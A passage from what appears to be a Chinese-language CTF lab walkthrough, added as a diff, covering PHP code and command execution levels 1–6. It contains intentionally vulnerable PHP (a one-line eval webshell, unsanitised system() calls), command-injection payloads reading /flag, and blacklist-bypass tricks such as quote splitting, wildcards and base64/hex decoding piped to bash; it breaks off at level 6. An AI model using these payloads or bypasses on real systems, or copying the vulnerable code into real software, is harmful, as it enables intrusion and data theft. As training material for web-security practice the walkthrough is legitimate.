+<td>Command Execution</td>
+<td>在 OS 层面执行系统指令（如 <code>cat /flag</code>）</td>
+</tr>
+<tr>
+<td><strong>代码执行</strong></td>
+<td>Code Execution</td>
+<td>执行该语言的任意代码（如 <code>eval("echo $flag;")</code>）</td>
+</tr>
+</tbody>
+</table>
+<p><strong>关键结论：</strong> 代码执行 &gt; 命令执行。代码执行能调用命令执行函数（如 <code>eval("system('cat /etc/passwd')")</code>），反之则不行。</p>
+<h3>详解</h3>
+<p><strong>1. <code>eval($code)</code> —— PHP 代码执行</strong></p>
+<p><code>eval()</code> 是 PHP 中最直接的代码执行函数。它把传入的字符串当作 PHP 代码来解析执行。在这里，变量 <code>$code</code> 的值是：</p>
+<pre><code class="language-php">&quot;include('flag.php');echo 'This will get the flag by eval PHP code: '.\$flag;&quot;
+</code></pre>
+<p>PHP 解析这个字符串时会：
+1. <code>include('flag.php')</code> 引入 flag 文件，该文件由 <code>get_flag.php</code> 生成，定义了 <code>$flag</code> 变量
+2. <code>echo ... \$flag</code> 输出 flag 的值（注意字符串中的 <code>\$flag</code> 被转义，在 <code>eval()</code> 执行时会解析为变量 <code>$flag</code>）</p>
+<p><strong>2. <code>system($bash)</code> —— PHP 命令执行</strong></p>
+<p><code>system()</code> 将字符串传给系统的 shell 执行。这里的 <code>$bash</code> 值经过 shell 解析：
+- <code>echo '...'</code> 和 <code>cat /flag</code> 都由 <code>/bin/sh</code> 执行
+- 两个命令在同一个字符串中，shell 按分隔符自动拆分执行</p>
+<p><strong>3. <code>get_flag.php</code> 的工作机制</strong></p>
+<p><code>get_flag.php</code> 从 <code>/flag</code> 文件（由 Docker 启动脚本在容器启动时写入）读取 flag，然后动态生成一个 <code>flag.php</code> 文件：</p>
+<pre><code class="language-php">&lt;?php $flag = &quot;实际flag值&quot;; ?&gt;
+</code></pre>
+<p>这样后续所有关卡都可以通过 <code>include('flag.php')</code> 或 <code>include('get_flag.php')</code> 来获取 flag 变量。</p>
+<hr />
+<h2><a id="level-1"></a>Level 1 — 一句话木马和代码执行</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+include (&quot;get_flag.php&quot;);
+
+/*
+「代码执行(Code Execution)」在某个语言中，通过一些方式(通常为函数或者方法调用)执行该语言的任意代码的行为。
+当漏洞入口点可以执行任意代码时，我们称其为代码执行漏洞 —— 这种漏洞包含了通过语言中对接系统命令的函数来执行系统命令的情况。
+*/
+
+eval($_POST['a']);   // 一句话木马，通过 POST 参数 a 传入要执行的代码
+
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>解题方法</h3>
+<p><strong>方法一：直接输出 flag 变量</strong></p>
+<p>因为 <code>get_flag.php</code> 已被 include，<code>$flag</code> 变量已存在于当前作用域中：</p>
+<pre><code>POST: a=echo $flag;
+</code></pre>
+<p><strong>方法二：读取 /flag 文件</strong></p>
+<pre><code>POST: a=system('cat /flag');
+</code></pre>
+<p><strong>方法三：Webshell 管理工具</strong></p>
+<p>使用蚁剑/冰蝎/哥斯拉等工具连接，密码为 <code>a</code>：
+- 连接地址：<code>http://target/</code>
+- 连接密码：<code>a</code></p>
+<h3>详解</h3>
+<p>这是最经典的一句话木马形式：<code>&lt;?php @eval($_POST['password']); ?&gt;</code></p>
+<ul>
+<li><code>$_POST['a']</code> 从 HTTP POST 请求中读取参数 <code>a</code></li>
+<li><code>eval()</code> 直接执行传入的 PHP 代码</li>
+<li>因为 <code>get_flag.php</code> 中的 <code>include('flag.php')</code> 使得 <code>$flag</code> 变量在当前作用域可用，直接 <code>echo $flag</code> 即可</li>
+<li>为什么用 POST 而非 GET？POST 可以传输更长的 payload，且不会被服务器日志默认记录 URL 参数</li>
+</ul>
+<hr />
+<h2><a id="level-2"></a>Level 2 — PHP 代码执行函数</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+include (&quot;get_flag.php&quot;);
+global $flag;
+
+session_start();
+
+function hello_ctf($function, $content){
+    global $flag;
+    $code = $function . &quot;(&quot; . $content . &quot;);&quot;;
+    echo &quot;Your Code: $code &lt;br&gt;&quot;;
+    eval($code);                             // 最终执行
+}
+
+function get_fun(){
+    $func_list = ['eval','assert','call_user_func','create_function',
+                  'array_map','call_user_func_array','usort',
+                  'array_filter','array_reduce','preg_replace'];
+
+    if (!isset($_SESSION['random_func'])) {
+        $_SESSION['random_func'] = $func_list[array_rand($func_list)];
+    }
+    $random_func = $_SESSION['random_func'];
+    echo &quot;获得新的函数: $random_func&lt;br&gt;&quot;;
+    return $_SESSION['random_func'];
+}
+
+function start($act){
+    $random_func = get_fun();
+
+    if($act == &quot;r&quot;){                // GET: ?action=r 重置 session 换函数
+        session_unset();
+        session_destroy();
+    }
+
+    if ($act == &quot;submit&quot;){          // POST: content=...
+        $user_content = $_POST['content'];
+        hello_ctf($random_func, $user_content);
+    }
+}
+
+isset($_GET['action']) ? start($_GET['action']) : '';
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>组装机制</h3>
+<p><code>hello_ctf()</code> 的核心逻辑只有一行拼装：</p>
+<pre><code class="language-php">$code = $function . &quot;(&quot; . $content . &quot;);&quot;;
+eval($code);
+</code></pre>
+<p>用户的 <code>content</code> 被原封不动地插入到 <code>函数名(</code> 和 <code>);</code> 之间，然后整个语句被 <code>eval()</code> 执行。因此提交的 content 必须是合法的 PHP 函数参数。</p>
+<p><strong>示例：</strong> 抽到 <code>call_user_func</code>，content 提交 <code>'print_r',$flag</code>
+→ 拼装为 <code>call_user_func('print_r',$flag);</code>
+→ <code>eval("call_user_func('print_r',$flag);")</code> → 调用 <code>print_r($flag)</code> 输出 flag</p>
+<p><strong>重要特性 — PHP 参数求值顺序：</strong> PHP 在调用函数之前会<strong>从左到右</strong>依次计算每个参数的值。这意味着即使某函数（如 <code>usort</code>、<code>array_filter</code>）的"正经"用法不会输出 flag，但只要把 <code>print_r($flag)</code> 放在参数列表中，<code>print_r</code> 就会在函数被调用之前执行，flag 就会作为"副作用"被输出。</p>
+<p><strong>操作流程：</strong>
+1. 访问 <code>?action=</code> 获取一个随机抽到的函数
+2. 根据下面的函数对照表选择对应的 content 值
+3. POST 提交到 <code>?action=submit</code>，参数名 <code>content=&lt;payload&gt;</code>
+4. 如果对抽到的函数不满意，访问 <code>?action=r</code> 清空 session 重新抽</p>
+<hr />
+<h3>各函数解题方法详解</h3>
+<hr />
+<h4>① eval — 直接执行 PHP 代码</h4>
+<p><code>eval()</code> 将字符串作为 PHP 代码执行，是最直接的代码执行函数。</p>
+<p><strong>Payload：</strong></p>
+<pre><code>content = 'echo $flag;'
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">eval('echo $flag;');
+</code></pre>
+<p>eval 将 <code>echo $flag;</code> 作为 PHP 代码执行，由于 <code>hello_ctf()</code> 函数中声明了 <code>global $flag</code>，<code>$flag</code> 在当前作用域中可用。</p>
+<p><strong>其他可用 payload：</strong></p>
+<pre><code>'var_dump($flag);'        # 打印变量类型和值
+'print_r($flag);'         # 打印变量
+'system(&quot;cat /flag&quot;);'    # 直接执行系统命令读 /flag 文件
+</code></pre>
+<hr />
+<h4>② assert — 断言执行（PHP &lt; 8.0）</h4>
+<p>PHP 8.0 之前，<code>assert()</code> 如果传入字符串，会将该字符串作为 PHP 代码通过 <code>eval()</code> 执行。</p>
+<p><strong>Payload：</strong></p>
+<pre><code>content = 'echo $flag;'
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">assert('echo $flag;');
+</code></pre>
+<p>assert 将字符串 <code>'echo $flag;'</code> 传给内部 eval 执行。</p>
+<blockquote>
+<p><strong>注意：</strong> <code>assert(print_r($flag))</code> 也可以工作，此时 <code>print_r($flag)</code> 先执行并输出 flag，返回 true，然后 assert 校验 true 通过。但这是副作用方式，不如直接传字符串清晰。</p>
+</blockquote>
+<hr />
+<h4>③ call_user_func — 回调函数调用</h4>
+<p><code>call_user_func(callback, ...args)</code> 调用第一个参数指定的回调函数，后续参数传给该回调。</p>
+<p><strong>Payload：</strong></p>
+<pre><code>content = 'print_r',$flag
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">call_user_func('print_r',$flag);
+</code></pre>
+<p>执行流程：
+1. <code>call_user_func</code> 收到两个参数：回调名 <code>'print_r'</code> 和参数值 <code>$flag</code>
+2. 底层调用 <code>print_r($flag)</code>
+3. <code>print_r</code> 输出 <code>$flag</code> 的值到响应页面</p>
+<p><strong>其他可用 payload：</strong></p>
+<pre><code>'var_dump',$flag           # var_dump($flag) 输出类型和值
+'printf','%s',$flag        # printf('%s',$flag) 格式化输出
+'assert',$flag             # assert($flag) 如果 $flag 是字符串
+</code></pre>
+<hr />
+<h4>④ create_function — 创建匿名函数并立即调用（PHP &lt; 7.2）</h4>
+<p><code>create_function(args, body)</code> 根据两个字符串参数创建一个匿名函数，<strong>返回该函数的引用但不自动调用</strong>。要输出 flag，必须创建后立即调用它。</p>
+<p><strong>Payload：</strong></p>
+<pre><code>content = '$f','echo $f;')($flag
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">create_function('$f','echo $f;')($flag);
+</code></pre>
+<p>执行流程：
+1. <code>create_function('$f', 'echo $f;')</code> — 创建一个匿名函数 <code>function($f) { echo $f; }</code>
+2. <code>($flag)</code> — 立即调用该匿名函数，传入 <code>$flag</code> 作为参数
+3. 匿名函数内 <code>echo $f;</code> 输出 flag 的值</p>
+<p><strong>为什么不能直接写 <code>'$a','echo $flag;'</code>：</strong>
+- <code>create_function('$a','echo $flag;')</code> 只创建了函数，没有调用它
+- 需要自己追加 <code>($flag)</code> 来调用。因为用户 content 后会自动补 <code>);</code>，所以在 content 中提前关闭 <code>)</code> 并追加调用 <code>($flag</code></p>
+<blockquote>
+<p><strong>注意：</strong> <code>$flag</code> 在 eval 作用域中可用（global $flag），它在被传给匿名函数之前已被 PHP 解析为实际值。</p>
+</blockquote>
+<hr />
+<h4>⑤ array_map — 对数组每个元素调用回调</h4>
+<p><code>array_map(callback, array)</code> 将回调函数应用于数组的每个元素，返回新数组。</p>
+<p><strong>Payload（推荐 — 直接回调）：</strong></p>
+<pre><code>content = 'print_r',[$flag]
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">array_map('print_r',[$flag]);
+</code></pre>
+<p>执行流程：
+1. <code>[$flag]</code> 创建一个包含 flag 值的单元素数组
+2. <code>array_map</code> 对数组中唯一的元素调用 <code>print_r</code>
+3. <code>print_r($flag)</code> 输出 flag</p>
+<p><strong>Payload（副作用方式 — 利用参数求值顺序）：</strong></p>
+<pre><code>content = $a,print_r($flag)
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">array_map($a,print_r($flag));
+</code></pre>
+<p>执行流程：
+1. PHP 先计算参数：<code>print_r($flag)</code> 执行并输出 flag（这是副作用），返回 true
+2. <code>array_map($a, true)</code> 执行——虽然 true 不是有效回调会导致警告，但 flag 已经输出了</p>
+<p><strong>其他可用 payload：</strong></p>
+<pre><code>'var_dump',[$flag]       # var_dump($flag) 更详细地输出
+'assert',[$flag]         # assert($flag) 对每个元素执行断言
+</code></pre>
+<hr />
+<h4>⑥ call_user_func_array — 回调函数调用（数组参数版）</h4>
+<p><code>call_user_func_array(callback, args_array)</code> 与 <code>call_user_func</code> 类似，但参数以数组形式传递。</p>
+<p><strong>Payload（推荐 — 直接回调）：</strong></p>
+<pre><code>content = 'print_r',[$flag]
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">call_user_func_array('print_r',[$flag]);
+</code></pre>
+<p>执行流程：
+1. <code>call_user_func_array</code> 将数组 <code>[$flag]</code> 展开为参数
+2. 底层调用 <code>print_r($flag)</code>
+3. 输出 flag</p>
+<p><strong>Payload（副作用方式 — 利用参数求值顺序）：</strong></p>
+<pre><code>content = print_r($flag),array()
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">call_user_func_array(print_r($flag),array());
+</code></pre>
+<p><code>print_r($flag)</code> 先执行输出 flag，返回值 true 作为 callback 参数。虽然后续调用会因 true 不是合法回调而出错，但 flag 已被输出。</p>
+<hr />
+<h4>⑦ usort — 自定义排序（副作用方式）</h4>
+<p><code>usort(&amp;$array, callback)</code> 用自定义比较函数对数组排序。要求<strong>第一个参数为数组引用</strong>，且回调仅在数组至少 2 个元素时被调用。</p>
+<p><strong>Payload（副作用方式）：</strong></p>
+<pre><code>content = $a,print_r($flag)
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">usort($a,print_r($flag));
+</code></pre>
+<p>执行流程：
+1. PHP 先计算参数值：<code>print_r($flag)</code> 执行并输出 flag（副作用），返回 true
+2. <code>usort($a, true)</code> 正式执行——true 不是合法回调，会报 Warning
+3. 但 flag 已经在第 1 步中被输出，不影响拿分</p>
+<p><strong>为什么 usort 只能走副作用方式：</strong>
+- <code>usort</code> 的回调是用来比较数组元素大小的，不是用来输出数据的
+- 即便传入合法的回调如 <code>usort([2,1], 'print_r')</code>，print_r 也只是被用来比较 2 和 1，其输出结果不可控
+- 所以要利用 PHP 参数求值顺序，在 <code>usort</code> 实际执行前就让 <code>print_r</code> 把 flag 输出来</p>
+<hr />
+<h4>⑧ array_filter — 数组过滤（副作用方式 / 回调方式均可）</h4>
+<p><code>array_filter($array, $callback)</code> 用回调函数过滤数组元素。</p>
+<p><strong>Payload（推荐 — 直接回调输出）：</strong></p>
+<pre><code>content = [$flag],'var_dump'
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">array_filter([$flag],'var_dump');
+</code></pre>
+<p>执行流程：
+1. <code>[$flag]</code> 创建一个包含 flag 值的单元素数组
+2. <code>array_filter</code> 对每个元素调用 <code>var_dump</code>——<code>var_dump($flag)</code> 输出 flag
+3. <code>var_dump</code> 返回 null，array_filter 将其视为"不保留该元素"</p>
+<p><strong>Payload（副作用方式）：</strong></p>
+<pre><code>content = $a,print_r($flag)
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">array_filter($a,print_r($flag));
+</code></pre>
+<p><code>print_r($flag)</code> 先执行输出 flag，然后 <code>array_filter</code> 用返回值 true 作为回调（会因 true 不是合法回调而警告，但 flag 已输出）。</p>
+<hr />
+<h4>⑨ array_reduce — 数组迭代归约（副作用方式 / 回调方式均可）</h4>
+<p><code>array_reduce($array, $callback, $initial)</code> 用回调函数迭代地将数组归约为单一值。</p>
+<p><strong>Payload（推荐 — 直接回调输出）：</strong></p>
+<pre><code>content = [$flag],'var_dump'
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">array_reduce([$flag],'var_dump');
+</code></pre>
+<p>执行流程：
+1. <code>[$flag]</code> 创建一个包含 flag 值的单元素数组
+2. <code>array_reduce</code> 调用 <code>var_dump(null, $flag)</code>，其中 null 是未传 initial 时的默认初始值
+3. <code>var_dump</code> 会依次打印 null 和 $flag 的值</p>
+<p><strong>Payload（副作用方式）：</strong></p>
+<pre><code>content = $a,print_r($flag)
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">array_reduce($a,print_r($flag));
+</code></pre>
+<p>同样利用参数求值顺序，<code>print_r($flag)</code> 先执行输出 flag。</p>
+<hr />
+<h4>⑩ preg_replace — 正则替换（利用 /e 模式或副作用）</h4>
+<p><code>preg_replace($pattern, $replacement, $subject)</code> 执行正则搜索替换。如果 pattern 带 <code>/e</code> 修饰符（PHP &lt; 7.0），replacement 会被当作 PHP 代码执行。</p>
+<p><strong>Payload（副作用方式 — 适用于所有 PHP 版本）：</strong></p>
+<pre><code>content = '/./','',${print_r($flag)}
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">preg_replace('/./','',${print_r($flag)});
+</code></pre>
+<p>执行流程：
+1. PHP 先计算参数：<code>${print_r($flag)}</code> 中的 <code>print_r($flag)</code> 先执行并输出 flag（副作用）
+2. <code>print_r</code> 返回 true（自动转为字符串 "1"）
+3. <code>${"1"}</code> 尝试访问名为 "1" 的变量，触发 Notice 但无关紧要
+4. <code>preg_replace('/./', '', "&lt;变量1的值&gt;")</code> 执行完毕（但 flag 已在第 1 步输出）</p>
+<p><strong>Payload（/e 模式 — 仅 PHP &lt; 7.0 有效）：</strong></p>
+<pre><code>content = '/./e','echo $flag;','a'
+</code></pre>
+<p><strong>拼装后实际执行的代码：</strong></p>
+<pre><code class="language-php">preg_replace('/./e','echo $flag;','a');
+</code></pre>
+<ul>
+<li>正则 <code>/./e</code> 匹配任意单个字符，<code>/e</code> 修饰符使 replacement 作为 PHP 代码执行</li>
+<li>匹配到 <code>a</code> 后，<code>'echo $flag;'</code> 被 eval 执行，输出 flag</li>
+</ul>
+<blockquote>
+<p><strong>注意：</strong> <code>/e</code> 修饰符在 PHP 5.5 废弃、PHP 7.0 移除。本靶场使用 PHP 7.3，因此 /e 方式不可用，应使用副作用方式。</p>
+</blockquote>
+<hr />
+<h3>快速参考表</h3>
+<table>
+<thead>
+<tr>
+<th>函数</th>
+<th>POST <code>content</code></th>
+<th>拼装后实际执行</th>
+<th>方式</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>eval</code></td>
+<td><code>'echo $flag;'</code></td>
+<td><code>eval('echo $flag;');</code></td>
+<td>直接代码执行</td>
+</tr>
+<tr>
+<td><code>assert</code></td>
+<td><code>'echo $flag;'</code></td>
+<td><code>assert('echo $flag;');</code></td>
+<td>字符串转 eval (PHP&lt;8.0)</td>
+</tr>
+<tr>
+<td><code>call_user_func</code></td>
+<td><code>'print_r',$flag</code></td>
+<td><code>call_user_func('print_r',$flag);</code></td>
+<td>回调调用 print_r($flag)</td>
+</tr>
+<tr>
+<td><code>create_function</code></td>
+<td><code>'$f','echo $f;')($flag</code></td>
+<td><code>create_function('$f','echo $f;')($flag);</code></td>
+<td>创建匿名函数 → 立即调用</td>
+</tr>
+<tr>
+<td><code>array_map</code></td>
+<td><code>'print_r',[$flag]</code></td>
+<td><code>array_map('print_r',[$flag]);</code></td>
+<td>回调作用于数组元素</td>
+</tr>
+<tr>
+<td><code>call_user_func_array</code></td>
+<td><code>'print_r',[$flag]</code></td>
+<td><code>call_user_func_array('print_r',[$flag]);</code></td>
+<td>回调调用（数组传参）</td>
+</tr>
+<tr>
+<td><code>usort</code></td>
+<td><code>$a,print_r($flag)</code></td>
+<td><code>usort($a,print_r($flag));</code></td>
+<td>参数求值副作用输出</td>
+</tr>
+<tr>
+<td><code>array_filter</code></td>
+<td><code>[$flag],'var_dump'</code></td>
+<td><code>array_filter([$flag],'var_dump');</code></td>
+<td>回调作用于数组元素</td>
+</tr>
+<tr>
+<td><code>array_reduce</code></td>
+<td><code>[$flag],'var_dump'</code></td>
+<td><code>array_reduce([$flag],'var_dump');</code></td>
+<td>回调作用于数组元素</td>
+</tr>
+<tr>
+<td><code>preg_replace</code></td>
+<td><code>'/./','',${print_r($flag)}</code></td>
+<td><code>preg_replace('/./','',${print_r($flag)});</code></td>
+<td>参数求值副作用输出</td>
+</tr>
+</tbody>
+</table>
+<h3>关键知识点总结</h3>
+<ol>
+<li><strong>组装机制：</strong> <code>hello_ctf()</code> 将用户输入拼成 <code>函数(content);</code> 后 eval 执行</li>
+<li><strong>副作用输出：</strong> PHP 从左到右计算函数参数，即使函数本身不支持输出，只要把 <code>print_r($flag)</code> 放进参数列表就能抢在函数执行前输出 flag</li>
+<li><strong>create_function 特殊处理：</strong> 该函数只创建函数不调用，需要在 content 中提前关闭 <code>)</code> 并追加调用 <code>($flag)</code></li>
+<li><strong>换函数：</strong> <code>?action=r</code> 重置 session，重新随机抽取函数</li>
+<li><strong>版本注意：</strong> <code>create_function()</code> PHP 7.2 废弃/8.0 移除；<code>preg_replace /e</code> PHP 7.0 移除；此靶场使用 PHP 7.3</li>
+</ol>
+<hr />
+<h2><a id="level-3"></a>Level 3 — 命令执行</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+/*
+「命令执行(Command Execution)」通常指的是在操作系统层面上执行预定义的指令或脚本。
+当漏洞入口点只能执行系统命令时，我们称该漏洞为命令执行漏洞。
+*/
+
+system($_POST['a']);
+
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>解题方法</h3>
+<pre><code>POST: a=cat /flag
+</code></pre>
+<p>与 Level 1 本质相同，只不过入口函数从 <code>eval()</code> 换成了 <code>system()</code>。</p>
+<h3>详解</h3>
+<p><code>system()</code> 函数：
+- 执行系统命令并<strong>直接输出</strong>结果到响应体
+- 执行成功返回输出的最后一行，失败返回 false
+- 底层通过 <code>/bin/sh -c "command"</code> 来执行，sh 通常是系统的默认 shell 软连接</p>
+<hr />
+<h2><a id="level-4"></a>Level 4 — Shell 运算符</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+function hello_server($ip){
+    system(&quot;ping -c 1 $ip&quot;);    // 直接将用户输入拼接到 shell 命令中
+}
+
+isset($_GET['ip']) ? hello_server($_GET['ip']) : null;
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>用户输入的 <code>$ip</code> 被直接拼接到 <code>system()</code> 中执行：<code>ping -c 1 &lt;用户输入&gt;</code></p>
+<p>没有任何过滤或转义，类注入点。攻击者可以在 IP 后使用 Shell 运算符追加任意命令。</p>
+<h3>解题方法</h3>
+<pre><code class="language-bash"># 方法1: &amp;&amp; — 前命令成功才执行后续（ping 1.1.1.1 能通）
+?ip=1.1.1.1&amp;&amp;cat /flag
+
+# 方法2: || — 前命令失败才执行后续（ping x 因无法解析而失败）
+?ip=||cat /flag
+
+# 方法3: ; — 无论成败都执行
+?ip=;cat /flag
+
+# 方法4: &amp; — 后台并行执行（需 URL 编码为 %26，因为 &amp; 是 URL 参数分隔符）
+?ip=%26cat /flag
+</code></pre>
+<h3>Shell 运算符详解</h3>
+<table>
+<thead>
+<tr>
+<th>运算符</th>
+<th>名称</th>
+<th>执行条件</th>
+<th>示例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>&amp;&amp;</code></td>
+<td>逻辑与</td>
+<td>cmd1 成功 (exit 0) 才执行 cmd2</td>
+<td><code>cmd1 &amp;&amp; cmd2</code></td>
+</tr>
+<tr>
+<td><code>\|\|</code></td>
+<td>逻辑或</td>
+<td>cmd1 失败 (exit != 0) 才执行 cmd2</td>
+<td><code>cmd1 \|\| cmd2</code></td>
+</tr>
+<tr>
+<td><code>\|</code></td>
+<td>管道</td>
+<td>cmd1 的输出作为 cmd2 的输入</td>
+<td><code>cmd1 \| cmd2</code></td>
+</tr>
+<tr>
+<td><code>;</code></td>
+<td>分隔符</td>
+<td>无论 cmd1 是否成功都执行 cmd2</td>
+<td><code>cmd1 ; cmd2</code></td>
+</tr>
+<tr>
+<td><code>&amp;</code></td>
+<td>后台</td>
+<td>cmd1 放入后台，立即执行 cmd2</td>
+<td><code>cmd1 &amp; cmd2</code></td>
+</tr>
+</tbody>
+</table>
+<p><strong>扩展 — 其他 Shell 特殊符号：</strong></p>
+<table>
+<thead>
+<tr>
+<th>符号</th>
+<th>作用</th>
+<th>示例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>`</code></td>
+<td>命令替换（反引号）</td>
+<td><code>echo `whoami`</code></td>
+</tr>
+<tr>
+<td><code>$()</code></td>
+<td>命令替换（推荐）</td>
+<td><code>echo $(whoami)</code></td>
+</tr>
+<tr>
+<td><code>&gt;</code></td>
+<td>重定向输出（覆盖）</td>
+<td><code>echo hi &gt; file.txt</code></td>
+</tr>
+<tr>
+<td><code>&lt;</code></td>
+<td>重定向输入</td>
+<td><code>cat &lt; file.txt</code></td>
+</tr>
+<tr>
+<td><code>&gt;&gt;</code></td>
+<td>重定向输出（追加）</td>
+<td><code>echo hi &gt;&gt; file.txt</code></td>
+</tr>
+<tr>
+<td><code>\</code></td>
+<td>转义字符</td>
+<td><code>echo \$HOME</code></td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2><a id="level-5"></a>Level 5 — 黑名单式过滤</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+function hello_shell($cmd){
+    if(preg_match(&quot;/flag/&quot;, $cmd)){     // 黑名单：包含 &quot;flag&quot; 就拦截
+        die(&quot;WAF!&quot;);
+    }
+    system($cmd);
+}
+
+isset($_GET['cmd']) ? hello_shell($_GET['cmd']) : null;
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
+<p>只过滤了字符串 <code>flag</code>，没有递归过滤、不限制长度、不过滤其他字符。绕过它的核心理念是：<strong>让 shell 看到的最终命令包含 <code>flag</code>，但传递给 PHP 的字符串本身不包含连续的 "flag" 四个字母。</strong></p>
+<h3>解题方法 &amp; 详细解析</h3>
+<h4>方法一：空字符（引号）绕过</h4>
+<pre><code class="language-bash">?cmd=cat /f''lag
+?cmd=cat /f'l'ag
+?cmd=cat /f&quot;l&quot;ag
+</code></pre>
+<p><strong>原理：</strong> Shell 将 <code>''</code> 和 <code>""</code> 视为空字符串，在解析时直接忽略它们。<code>/f''lag</code> 经 shell 解析后仍然是 <code>/flag</code>，但 PHP 正则看到的是 <code>f''lag</code>，不匹配 <code>/flag/</code> 模式。</p>
+<h4>方法二：通配符绕过</h4>
+<pre><code class="language-bash">?cmd=cat /f*           # * 匹配零到多个字符，f* 可匹配 flag
+?cmd=cat /???/?a?      # ? 匹配单个字符，精确匹配 /bin/cat 和 /flag 的路径
+</code></pre>
+<p><strong>Shell 通配符速查：</strong></p>
+<table>
+<thead>
+<tr>
+<th>通配符</th>
+<th>含义</th>
+<th>示例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>*</code></td>
+<td>匹配零个或多个任意字符</td>
+<td><code>/f*</code> 匹配 <code>/flag</code>, <code>/foo</code>, <code>/f</code></td>
+</tr>
+<tr>
+<td><code>?</code></td>
+<td>匹配恰好一个字符</td>
+<td><code>/???g</code> 匹配 <code>/flag</code></td>
+</tr>
+<tr>
+<td><code>[]</code></td>
+<td>匹配括号内任意一个字符</td>
+<td><code>/fla[g-z]</code> 匹配 <code>/flag</code></td>
+</tr>
+<tr>
+<td><code>[^]</code></td>
+<td>匹配不在括号内的任意字符</td>
+<td><code>/fla[^a-f]</code> 匹配 <code>/flag</code></td>
+</tr>
+<tr>
+<td><code>{}</code></td>
+<td>匹配括号内任意一个字符串</td>
+<td><code>/fl{ag,og}</code> 匹配 <code>/flag</code> 和 <code>/flog</code></td>
+</tr>
+</tbody>
+</table>
+<h4>方法三：赋值与拼接</h4>
+<pre><code class="language-bash">?cmd=a=c;b=at;c=fla;d=g;$a$b /$c$d
+</code></pre>
+<p>URL 编码后：</p>
+<pre><code>?cmd=a%3Dc%3Bb%3Dat%3Bc%3Dfla%3Bd%3Dg%3B%24a%24b%20%2F%24c%24d
+</code></pre>
+<p><strong>原理：</strong> 在 shell 中用变量赋值存储各个字符片段，然后通过 <code>$变量名</code> 引用拼接。<code>a=c; b=at</code> → <code>$a$b</code> = <code>cat</code>，同理 <code>$c$d</code> = <code>flag</code>。</p>
+<h4>方法四：反斜杠转义</h4>
+<pre><code class="language-bash">?cmd=ca\t /fla\g
+</code></pre>
+<p><strong>原理：</strong> Shell 中的 <code>\</code> 会转义下一个字符。<code>\t</code> 转义后仍然是 <code>t</code>，<code>\g</code> 转义后仍然是 <code>g</code>。PHP 的正则匹配看到的是 <code>ca\t /fla\g</code>，不包含连续的 <code>flag</code>。</p>
+<h4>方法五：利用未定义的 Shell 变量</h4>
+<pre><code class="language-bash">?cmd=ca$1t /fl$@ag
+?cmd=ca$1t /fl$1ag
+</code></pre>
+<p><strong>原理：</strong> Shell 特殊变量 <code>$1</code>, <code>$2</code>, ..., <code>$9</code> 代表脚本参数，在 <code>system()</code> 调用的 shell 中这些变量未定义，值为空字符串。<code>$@</code> 在无参数时也为空。</p>
+<h4>方法六：编码/进制绕过</h4>
+<pre><code class="language-bash"># Base64 编码
+?cmd=cat &quot;$(echo 'L2ZsYWc=' | base64 -d)&quot;
+?cmd=`echo &quot;Y2F0IC9mbGFn&quot;|base64 -d`
+?cmd=echo &quot;Y2F0IC9mbGFn&quot;|base64 -d|bash
+
+# 十六进制编码
+?cmd=echo -n 636174202f666c6167 | xxd -r -p | bash
+
+# 八进制转义（bash 特性）
+?cmd=$(printf &quot;\143\141\164\040\057\146\154\141\147&quot;)
+</code></pre>
+<p><strong>原理：</strong>
+- <code>echo 'L2ZsYWc=' | base64 -d</code> 将 base64 字符串解码为 <code>/flag</code>
+- <code>echo "Y2F0IC9mbGFn" | base64 -d</code> 将 base64 字符串解码为 <code>cat /flag</code>
+- <code>xxd -r -p</code> 将十六进制字符串还原为原始字节
+- <code>printf "\143\141\164\040\057\146\154\141\147"</code> 将八进制序列转换为字符 <code>cat /flag</code></p>
+<hr />
+<h2><a id="level-6"></a>Level 6 — 通配符匹配绕过</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+
+function hello_shell($cmd){
+    if(preg_match(&quot;/[b-zA-Z_@#%^&amp;*:{}\-\+&lt;&gt;\&quot;|`;\[\]]/&quot;, $cmd)){
+        die(&quot;WAF!&quot;);                       // 过滤了字母 b-z, B-Z，但保留了 a 和数字
+    }
+    system($cmd);
+}
+
+isset($_GET['cmd']) ? hello_shell($_GET['cmd']) : null;
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<h3>漏洞分析</h3>
